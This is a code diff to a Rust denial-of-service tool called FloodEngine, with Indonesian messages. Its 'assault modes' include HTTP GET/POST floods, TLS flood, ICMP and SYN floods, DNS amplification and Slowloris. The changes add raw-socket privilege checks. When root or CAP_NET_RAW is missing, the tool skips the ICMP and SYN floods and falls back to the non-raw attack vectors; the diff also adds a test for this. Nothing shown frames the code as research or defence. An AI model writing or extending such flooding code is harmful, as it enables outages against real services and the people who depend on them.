@@ -531,6 +531,16 @@ impl FloodEngine {
                         );
                     }
                 };
+                if let Err(err) = check_raw_socket(Protocol::ICMPV4, "icmp") {
+                    return failed(
+                        &raw_url,
+                        req.mode,
+                        duration,
+                        workers,
+                        vec![err],
+                        Some("permission".into()),
+                    );
+                }
                 let payload = req
                     .options
                     .payload_bytes
@@ -554,7 +564,11 @@ impl FloodEngine {
                 }
                 for handle in handles {
                     match handle.await {
-                        Ok(Err(err)) => notes.push(err),
+                        Ok(Err(err)) => {
+                            if !notes.contains(&err) {
+                                notes.push(err);
+                            }
+                        }
                         Ok(Ok(())) => {}
                         Err(err) => notes.push(format!("icmp worker crashed: {err}")),
                     }
@@ -589,6 +603,16 @@ impl FloodEngine {
                     .options
                     .port
                     .unwrap_or_else(|| parsed.port_or_known_default().unwrap_or(80));
+                if let Err(err) = check_raw_socket(Protocol::TCP, "syn") {
+                    return failed(
+                        &raw_url,
+                        req.mode,
+                        duration,
+                        workers,
+                        vec![err],
+                        Some("permission".into()),
+                    );
+                }
                 let workers = workers.min(MAX_L4_WORKERS);
                 let mut handles = Vec::new();
                 for worker in 0..workers {
@@ -607,7 +631,11 @@ impl FloodEngine {
                 }
                 for handle in handles {
                     match handle.await {
-                        Ok(Err(err)) => notes.push(err),
+                        Ok(Err(err)) => {
+                            if !notes.contains(&err) {
+                                notes.push(err);
+                            }
+                        }
                         Ok(Ok(())) => {}
                         Err(err) => notes.push(format!("syn worker crashed: {err}")),
                     }
@@ -714,7 +742,7 @@ impl FloodEngine {
             .filter_map(|finding| finding.url.clone())
             .collect();
         let ok = sent > 0 || !findings.is_empty();
-        if sent == 0 && findings.is_empty() && errors == 0 {
+        if sent == 0 && findings.is_empty() && errors == 0 && notes.is_empty() {
             notes.push("tidak ada paket terkirim (rate limit terlalu rendah?)".into());
         }
 
@@ -778,8 +806,17 @@ impl FloodEngine {
         let target_port = parsed
             .port_or_known_default()
             .unwrap_or(if https { 443 } else { 80 });
-        let modes = assault_modes(req.include_raw, https);
+        let raw_capable = req.include_raw
+            && check_raw_socket(Protocol::ICMPV4, "icmp").is_ok()
+            && check_raw_socket(Protocol::TCP, "syn").is_ok();
+        let modes = assault_modes_for(req.include_raw, raw_capable, https);
         let mut notes = Vec::new();
+        if req.include_raw && !raw_capable {
+            notes.push(
+                "CAP_NET_RAW/root tidak tersedia; vektor raw (ICMP/SYN) dilewati dan dialihkan ke vektor L4/L7 non-raw (TCP/UDP/TLS/DNS/Slowloris/HTTP)"
+                    .into(),
+            );
+        }
         let mut findings = Vec::new();
         let mut stage_failures = Vec::new();
         let mut status_counts: BTreeMap<String, u64> = BTreeMap::new();
@@ -1864,7 +1901,18 @@ struct AssaultProbe {
     error: Option<String>,
 }
 
+fn check_raw_socket(protocol: Protocol, label: &str) -> Result<(), String> {
+    Socket::new(Domain::IPV4, Type::RAW, Some(protocol))
+        .map(|_| ())
+        .map_err(|e| format!("{label} raw socket (butuh CAP_NET_RAW/root): {e}"))
+}
+
+#[cfg(test)]
 fn assault_modes(include_raw: bool, https: bool) -> Vec<AttackMode> {
+    assault_modes_for(include_raw, include_raw, https)
+}
+
+fn assault_modes_for(include_raw: bool, raw_capable: bool, https: bool) -> Vec<AttackMode> {
     let mut modes = vec![
         AttackMode::HttpGetFlood,
         AttackMode::HttpPostFlood,
@@ -1876,11 +1924,10 @@ fn assault_modes(include_raw: bool, https: bool) -> Vec<AttackMode> {
         modes.push(AttackMode::TlsFlood);
     }
     if include_raw {
-        modes.extend([
-            AttackMode::IcmpFlood,
-            AttackMode::SynFlood,
-            AttackMode::DnsAmplification,
-        ]);
+        if raw_capable {
+            modes.extend([AttackMode::IcmpFlood, AttackMode::SynFlood]);
+        }
+        modes.push(AttackMode::DnsAmplification);
     }
     modes
 }
@@ -2843,6 +2890,12 @@ mod tests {
         assert!(full.contains(&AttackMode::TlsFlood));
         assert!(full.contains(&AttackMode::SynFlood));
         assert!(full.contains(&AttackMode::DnsAmplification));
+
+        let unprivileged = assault_modes_for(true, false, true);
+        assert!(unprivileged.contains(&AttackMode::TlsFlood));
+        assert!(unprivileged.contains(&AttackMode::DnsAmplification));
+        assert!(!unprivileged.contains(&AttackMode::IcmpFlood));
+        assert!(!unprivileged.contains(&AttackMode::SynFlood));
     }
 
     #[test]
